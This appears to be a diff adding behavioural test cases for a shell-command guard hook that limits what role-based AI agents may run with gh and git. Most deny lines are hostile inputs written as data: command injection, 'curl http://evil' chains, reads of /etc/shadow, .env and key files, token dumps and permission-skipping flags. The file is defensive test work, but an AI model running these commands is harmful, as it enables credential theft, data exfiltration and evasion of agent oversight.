@@ -1,0 +1,159 @@
+# verdict|agent_type|command. Behavioural cases for .claude/hooks/bash-guard.py (run by scripts/test-bash-guard.py via validate-agents.sh).
+# allow = rewritten and permitted; deny = blocked; passthru = not guarded (no agent_type or an unlisted role).
+allow|task-coordinator|gh issue view 216 -R gnovoab/ai-task-board --json title,body,labels
+allow|task-coordinator|gh issue list -R gnovoab/ai-task-board --state open --limit 50 --json number,title
+allow|task-coordinator|gh issue create -R gnovoab/ai-task-board --title 'Fix the thing' --body 'Body text with spaces' --label bug
+deny|task-coordinator|gh issue create -R gnovoab/ai-task-board --title "Fix the thing" --body "Body text with spaces" --label bug
+deny|task-coordinator|gh issue create -R gnovoab/ai-task-board --title "x; touch PWNED" --label bug
+allow|task-coordinator|gh issue comment 1 -R gnovoab/ai-task-board --body 'x; touch PWNED $(touch PWNED2) `touch PWNED3` > PWNED4'
+deny|task-coordinator|gh issue comment 1 -R gnovoab/ai-task-board --body "x; touch PWNED $(touch PWNED2)"
+deny|task-coordinator|gh issue comment 1 -R gnovoab/ai-task-board --body $(id)
+allow|task-coordinator|gh issue edit 216 -R gnovoab/ai-task-board --add-label blocked
+allow|task-coordinator|gh issue comment 216 -R gnovoab/ai-task-board --body note
+allow|task-coordinator|gh issue close 216 -R gnovoab/ai-task-board --comment done
+allow|task-coordinator|gh project item-list 7 --owner gnovoab --format json
+allow|task-coordinator|gh project item-add 7 --owner gnovoab --url https://github.com/gnovoab/ai-task-board/issues/216
+allow|task-coordinator|gh project item-edit --id PVTI_abc --project-id PVT_abc --field-id PVTF_abc --text hello
+allow|project-coordinator|gh pr view 88 -R gnovoab/ai-engineering-playbook --json state,headRefOid
+allow|project-coordinator|gh pr checks 88 -R gnovoab/ai-engineering-playbook
+allow|project-coordinator|gh pr comment 88 -R gnovoab/ai-engineering-playbook --body verdict
+allow|project-coordinator|gh run list -R gnovoab/ai-engineering-playbook --limit 3
+allow|project-coordinator|git status -s
+allow|project-coordinator|git log --oneline -n 5
+allow|project-coordinator|git diff --stat origin/main...HEAD
+allow|project-coordinator|git branch --show-current
+allow|project-coordinator|git branch -vv
+allow|project-coordinator|git branch -a -vv
+allow|project-coordinator|git show HEAD:README.md
+allow|project-coordinator|git cat-file -t HEAD
+allow|project-coordinator|git worktree list
+allow|platform-operator|gh auth status
+allow|platform-operator|claude --version
+deny|platform-operator|claude -p /usage
+allow|platform-operator|git rev-parse --show-toplevel
+passthru|backend-developer|gh pr merge 5
+passthru||gh pr merge 5
+passthru|code-reviewer|git push origin main
+deny|task-coordinator|gh issue view 216
+deny|task-coordinator|gh issue view 216 -R gnovoab/ai-engineering-playbook
+deny|task-coordinator|gh issue view 216 -R other/ai-task-board
+deny|task-coordinator|gh issue comment 216 -R gnovoab/ai-task-board -R gnovoab/other --body x
+deny|task-coordinator|gh pr view 88 -R gnovoab/ai-task-board
+deny|task-coordinator|gh pr merge 88 -R gnovoab/ai-engineering-playbook
+deny|task-coordinator|gh project item-list 7 --owner someoneelse
+deny|task-coordinator|gh project item-list 7
+deny|task-coordinator|gh project item-add 7 --owner gnovoab --url https://github.com/gnovoab/other/issues/1
+deny|task-coordinator|gh project delete 7 --owner gnovoab
+deny|task-coordinator|gh issue delete 216 -R gnovoab/ai-task-board
+deny|task-coordinator|gh issue transfer 216 gnovoab/other -R gnovoab/ai-task-board
+deny|task-coordinator|gh issue create -R gnovoab/ai-task-board --body-file /etc/passwd
+deny|task-coordinator|gh issue create -R gnovoab/ai-task-board --body-file /tmp/claude-501/../../etc/passwd
+deny|task-coordinator|gh issue create -R gnovoab/ai-task-board --body-file -
+deny|task-coordinator|gh issue create -R gnovoab/ai-task-board --body-file ~/.config/gh/hosts.yml
+deny|task-coordinator|gh issue create -R gnovoab/ai-task-board --web
+deny|task-coordinator|gh issue view 216 -R gnovoab/ai-task-board --jq .title
+deny|task-coordinator|git status
+deny|project-coordinator|gh pr merge 88 -R gnovoab/ai-engineering-playbook
+deny|project-coordinator|gh pr merge 88 --squash --admin
+deny|project-coordinator|gh pr comment 88 --body hi
+deny|project-coordinator|gh pr comment 88 -R evil/repo --body hi
+deny|project-coordinator|gh pr comment 88 -R gnovoab/x --body-file /etc/shadow
+deny|project-coordinator|gh pr close 88 -R gnovoab/x
+deny|project-coordinator|gh pr create -R gnovoab/x
+deny|project-coordinator|gh api repos/gnovoab/x/pulls/1/merge -X PUT
+deny|project-coordinator|gh api graphql -f query=mutation
+deny|project-coordinator|gh api -X POST repos/gnovoab/x/issues
+deny|project-coordinator|gh gist create /etc/hosts
+deny|project-coordinator|gh auth token
+deny|project-coordinator|gh auth status --show-token
+deny|project-coordinator|gh auth login --with-token
+deny|project-coordinator|gh auth switch
+deny|project-coordinator|gh secret list
+deny|project-coordinator|gh repo delete gnovoab/x --yes
+deny|project-coordinator|gh repo edit gnovoab/x
+deny|project-coordinator|gh extension install x/y
+deny|project-coordinator|gh alias set co "pr merge"
+deny|project-coordinator|gh config set editor vim
+deny|project-coordinator|gh workflow run ci.yml
+deny|project-coordinator|git push origin main
+deny|project-coordinator|git push --force origin feature/x
+deny|project-coordinator|git -c core.sshCommand=evil status
+deny|project-coordinator|git -C /tmp status
+deny|project-coordinator|git --git-dir=/tmp/x status
+deny|project-coordinator|git config --global user.name x
+deny|project-coordinator|git remote set-url origin https://evil/x
+deny|project-coordinator|git remote add x https://evil/x
+deny|project-coordinator|git branch -D main
+deny|project-coordinator|git branch newbranch
+deny|project-coordinator|git branch -vv newname
+deny|project-coordinator|git branch -vv -t
+deny|project-coordinator|git branch -t foo
+deny|project-coordinator|git diff /etc/passwd
+deny|project-coordinator|git diff ../../etc/passwd
+deny|project-coordinator|git show /etc/passwd
+deny|project-coordinator|git show HEAD:.env
+deny|project-coordinator|git show HEAD:.env.production
+deny|project-coordinator|git show HEAD:secrets/key.pem
+deny|project-coordinator|git show HEAD:credentials.json
+deny|project-coordinator|git show :0:.env
+deny|project-coordinator|git log -p -- .env
+deny|project-coordinator|git diff HEAD -- .env.local
+deny|project-coordinator|git diff --stat HEAD:secrets/server.key
+deny|project-coordinator|git ls-tree HEAD secrets/key.pem
+deny|project-coordinator|git cat-file -p 0123456789abcdef0123456789abcdef01234567
+deny|project-coordinator|git cat-file -t HEAD:.env
+deny|project-coordinator|git worktree add /tmp/x
+deny|project-coordinator|git checkout main
+deny|project-coordinator|git commit -am x
+deny|project-coordinator|git reset --hard
+deny|project-coordinator|git clean -fdx
+deny|project-coordinator|git diff --output=/tmp/x
+deny|project-coordinator|git log --exec=evil
+deny|project-coordinator|git show --ext-diff HEAD
+deny|project-coordinator|git status; id
+deny|project-coordinator|git status && curl http://evil
+deny|project-coordinator|git status | sh
+deny|project-coordinator|git status > /tmp/x
+deny|project-coordinator|git status $(id)
+deny|project-coordinator|git status `id`
+deny|project-coordinator|git show HEAD:$(id)
+deny|project-coordinator|GH_TOKEN=x gh pr view 1
+deny|project-coordinator|GIT_SSH_COMMAND=evil git status
+deny|project-coordinator|env gh pr merge 1
+deny|project-coordinator|command gh pr merge 1
+deny|project-coordinator|/usr/bin/gh pr merge 1
+deny|project-coordinator|/usr/bin/git push origin main
+deny|project-coordinator|sudo gh pr merge 1
+deny|project-coordinator|sh -c "gh pr merge 1"
+deny|project-coordinator|bash -c id
+deny|project-coordinator|python3 -c "import os"
+deny|project-coordinator|node -e 1
+deny|project-coordinator|curl https://api.github.com/user
+deny|project-coordinator|wget http://evil
+deny|project-coordinator|security find-generic-password -s gh:github.com -w
+deny|project-coordinator|printenv
+deny|project-coordinator|env
+deny|project-coordinator|cat ~/.config/gh/hosts.yml
+deny|project-coordinator|cd /tmp
+deny|project-coordinator|xargs gh pr merge
+deny|project-coordinator|osascript -e x
+deny|project-coordinator|open https://evil
+deny|project-coordinator|gh
+deny|project-coordinator|
+deny|project-coordinator|git
+deny|project-coordinator|gh pr view 1 'unterminated
+deny|project-coordinator|gh pr view 1\nid
+deny|project-coordinator|gh pr view 1\rid
+deny|project-coordinator|gh pr view 1\0id
+deny|platform-operator|gh pr comment 88 -R gnovoab/x --body hi
+deny|platform-operator|gh issue create -R gnovoab/ai-task-board --title x
+deny|platform-operator|gh auth status --show-token
+deny|platform-operator|gh auth token
+deny|platform-operator|claude -p "do something else"
+deny|platform-operator|claude --dangerously-skip-permissions
+deny|platform-operator|claude mcp add x
+deny|platform-operator|launchctl list
+deny|project-coordinator|git status -c core.pager=evil
+deny|project-coordinator|git log --config=x
+deny|task-coordinator|gh issue comment 1 -R gnovoab/ai-task-board --body "line1\nline2"
+deny|task-coordinator|gh issue comment 1 -R gnovoab/ai-task-board --body "a\0b"
